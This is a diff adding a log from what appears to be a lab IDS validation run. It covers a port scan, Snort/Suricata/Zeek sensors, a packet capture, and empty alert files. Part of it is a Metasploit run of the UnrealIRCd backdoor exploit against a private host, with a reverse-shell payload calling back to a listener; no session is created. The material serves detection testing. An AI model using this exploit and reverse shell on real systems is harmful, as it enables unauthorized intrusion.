@@ -1,0 +1,89 @@
+### tcp check 10:13:45
+Device "LAB_IF=eth1" does not exist.
+port 21 open
+port 22 open
+port 445 open
+port 6697 open
+### engines live
+engines on enp0s8, logs in /tmp/ids
+total 12
+-rw-r--r-- 1 root root 64 Dec 26 10:13 snort-run.log
+-rw-r--r-- 1 root root 67 Dec 26 10:13 suricata-run.log
+-rw-r--r-- 1 root root 77 Dec 26 10:13 zeek-run.log
+capture started on enp0s8 -> /tmp/netval.pcap
+2678 tcpdump -i enp0s8 -w /tmp/netval.pcap -U -s 0 -n
+### one exploit: unreal ircd backdoor 10:14:11
+[sudo] password for kali: [*] Processing /tmp/netval.rc for ERB directives.
+resource (/tmp/netval.rc)> setg RHOSTS 192.168.56.20
+RHOSTS => 192.168.56.20
+resource (/tmp/netval.rc)> setg LHOST 192.168.56.10
+LHOST => 192.168.56.10
+resource (/tmp/netval.rc)> setg LPORT 4445
+LPORT => 4445
+resource (/tmp/netval.rc)> use exploit/unix/irc/unreal_ircd_3281_backdoor
+[*] Using configured payload cmd/linux/http/x86/meterpreter/reverse_tcp
+resource (/tmp/netval.rc)> set RPORT 6697
+RPORT => 6697
+resource (/tmp/netval.rc)> set PAYLOAD cmd/unix/reverse
+PAYLOAD => cmd/unix/reverse
+resource (/tmp/netval.rc)> run
+[*] Started reverse TCP double handler on 192.168.56.10:4445 
+[*] 192.168.56.20:6697 - Running automatic check ("set AutoCheck false" to disable)
+[*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
+[*] 192.168.56.20:6697 - Trying to register a new IRC user: houston
+[+] 192.168.56.20:6697 - The target appears to be vulnerable. UnrealIRCd detected after registration
+[*] 192.168.56.20:6697 - Connected to 192.168.56.20:6697
+[*] 192.168.56.20:6697 - Sending IRC backdoor command
+[*] Exploit completed, but no session was created.
+resource (/tmp/netval.rc)> sleep 20
+resource (/tmp/netval.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/netval.rc)> exit -y
+capture stopped
+-rw-r--r-- 1 tcpdump tcpdump 51700 Dec 26 10:16 /tmp/netval.pcap
+[rsh sens try 1 rc=1: ]
+[rsh sens try 2 rc=1: ]
+[rsh sens try 3 rc=1: ]
+
+### alerts 10:17:01
+/tmp/sensor-ids.sh: line 175: /tmp/ids/alert: No such file or directory
+--- snort alerts: 0 lines
+/tmp/sensor-ids.sh: line 177: /tmp/ids/fast.log: No such file or directory
+--- suricata fast.log: 0 lines
+--- zeek logs
+/tmp/ids/snort-run.log
+/tmp/ids/suricata-run.log
+/tmp/ids/zeek-run.log
+--- zeek notice.log
+--- zeek http.log (first rows)
+### frames the sensor captured
+10:14:08.452156 IP6 fe80::a00:27ff:fe1a:2b22 > ff02::2: ICMP6, router solicitation, length 16
+10:14:31.642244 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:14:33.642313 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:14:33.644687 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:14:35.644359 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 50
+10:14:38.644780 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:14:38.645785 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 230
+10:14:40.644307 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:14:42.644481 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:14:44.645539 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:14:46.646277 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 189
+10:14:46.646848 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:48.648215 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:48.648727 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:50.649376 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:50.649377 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:52.650375 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:52.650375 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:54.650863 IP 192.168.56.20.137 > 192.168.56.255.137: UDP, length 68
+10:14:54.651283 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 177
+10:14:54.651589 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 230
+10:14:54.651835 IP 192.168.56.20.138 > 192.168.56.255.138: UDP, length 207
+10:15:08.361147 IP 192.168.56.10.32995 > 192.168.56.20.6697: Flags [S], seq 2903888549, win 64240, options [mss 1460,sackOK,TS val 2134559852 ecr 0,nop,wscale 9], length 0
+10:15:08.361147 IP 192.168.56.20.6697 > 192.168.56.10.32995: Flags [S.], seq 769407030, ack 2903888550, win 7240, options [mss 1460,sackOK,TS val 15133 ecr 2134559852,nop,wscale 0], length 0
+10:15:08.361147 IP 192.168.56.10.32995 > 192.168.56.20.6697: Flags [.], ack 1, win 126, options [nop,nop,TS val 2134559853 ecr 15133], length 0
